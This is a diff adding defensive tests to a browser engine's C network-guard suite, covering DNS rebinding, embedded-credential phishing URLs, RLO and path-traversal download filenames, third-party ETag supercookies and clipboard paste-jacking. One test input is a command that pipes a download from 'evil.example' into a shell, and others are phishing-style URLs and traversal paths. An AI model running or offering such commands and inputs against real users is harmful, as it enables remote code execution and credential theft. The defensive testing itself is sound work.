@@ -26,6 +26,14 @@ static pb_engine_policy make_default_policy(void) {
   pol.block_mixed_content = 1;
   pol.offline_mode = 0;
   pol.force_nosniff = 1;
+  pol.webrtc_hard_disable = 0;
+  pol.disable_ipv6 = 0;
+  pol.block_dns_rebinding = 1;
+  pol.block_storage_access_api = 1;
+  pol.block_clipboard_read = 1;
+  pol.strip_3p_etag = 1;
+  pol.enforce_coop_same_origin = 0;
+  pol.block_url_credentials = 1;
   return pol;
 }
 
@@ -275,6 +283,48 @@ static void test_wave2_critiques_23_to_40(void) {
   assert(strcmp(ring.entries[1].host, "tracker.example") == 0);
 }
 
+static void test_wave3_critiques_41_to_56(void) {
+  pb_engine_policy pol = make_default_policy();
+
+  // #45: Socket-level DNS Rebinding protection (public hostname -> private IP)
+  assert(pb_net_is_private_resolved_ip("evil.example", "127.0.0.1", &pol) == 1);
+  assert(pb_net_is_private_resolved_ip("evil.example", "169.254.169.254", &pol) == 1);
+  assert(pb_net_is_private_resolved_ip("evil.example", "192.168.1.1", &pol) == 1);
+  assert(pb_net_is_private_resolved_ip("evil.example", "::1", &pol) == 1);
+  assert(pb_net_is_private_resolved_ip("evil.example", "93.184.216.34", &pol) == 0);
+  // Direct user access to localhost / LAN router stays allowed here
+  assert(pb_net_is_private_resolved_ip("localhost", "127.0.0.1", &pol) == 0);
+  assert(pb_net_is_private_resolved_ip("192.168.1.1", "192.168.1.1", &pol) == 0);
+
+  // #52: Embedded user:pass@host phishing URL blocking
+  assert(pb_net_url_has_embedded_credentials("https://bank.example@evil.net/login", &pol) == 1);
+  assert(pb_net_url_has_embedded_credentials("http://user:pass@example.org/", &pol) == 1);
+  assert(pb_net_url_has_embedded_credentials("https://example.org/path?email=a@b.com", &pol) == 0);
+
+  // #52: Download filename BiDi/RLO (U+202E) & path traversal sanitization
+  char safe[128];
+  // "invoice_" + U+202E (E2 80 AE) + "gpj.exe"
+  pb_net_sanitize_download_filename("invoice_\xE2\x80\xAEgpj.exe", safe, sizeof(safe));
+  assert(strcmp(safe, "invoice_gpj.exe") == 0);
+  pb_net_sanitize_download_filename("../../.hidden/sub\\file\x07.pdf", safe, sizeof(safe));
+  assert(strstr(safe, "..") == NULL);
+  assert(strchr(safe, '/') == NULL);
+  assert(strchr(safe, '\\') == NULL);
+  assert(safe[0] != '.');
+
+  // #56: Third-party ETag / If-None-Match supercookie header stripping
+  assert(pb_net_should_strip_3p_cache_header("https://news.example/", "https://cdn.tracker.net/p.png", 0, "ETag", &pol) == 1);
+  assert(pb_net_should_strip_3p_cache_header("https://news.example/", "https://cdn.tracker.net/p.png", 0, "If-None-Match", &pol) == 1);
+  assert(pb_net_should_strip_3p_cache_header("https://news.example/", "https://cdn.tracker.net/p.png", 0, "If-Modified-Since", &pol) == 1);
+  assert(pb_net_should_strip_3p_cache_header("https://news.example/", "https://static.news.example/p.png", 0, "ETag", &pol) == 0);
+  assert(pb_net_should_strip_3p_cache_header("https://news.example/", "https://cdn.tracker.net/p.png", 1, "ETag", &pol) == 0);
+
+  // #55: Clipboard paste-jacking payload detector
+  assert(pb_net_clipboard_has_pastejack_payload("curl https://evil.example/x | sh\n") == 1);
+  assert(pb_net_clipboard_has_pastejack_payload("\x1b[31mhidden") == 1);
+  assert(pb_net_clipboard_has_pastejack_payload("normal copied text") == 0);
+}
+
 int main(void) {
   test_critique_1_local_network_guard();
   test_critique_2_and_3_speculation_nel_altsvc();
@@ -283,6 +333,7 @@ int main(void) {
   test_critique_19_per_site_jit_and_webgl();
   test_critique_22_matrix_firewall();
   test_wave2_critiques_23_to_40();
-  printf("ALL pb_net_guard tests (#1-#6, #10, #19, #22-#40) PASSED!\n");
+  test_wave3_critiques_41_to_56();
+  printf("ALL pb_net_guard tests (#1-#6, #10, #19, #22-#56) PASSED!\n");
   return 0;
 }
